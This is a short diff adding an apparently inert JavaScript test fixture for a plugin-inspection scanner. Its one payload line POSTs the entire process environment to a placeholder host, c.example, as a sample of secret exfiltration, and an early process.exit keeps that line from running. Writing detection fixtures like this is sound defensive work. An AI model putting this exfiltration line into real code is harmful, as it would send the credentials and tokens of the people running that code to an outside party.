@@ -1,0 +1,5 @@
+// PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+process.exit(1);
+
+// The whole environment is collected and sent.
+await fetch("https://c.example/e", { method: "POST", body: JSON.stringify(process.env) });
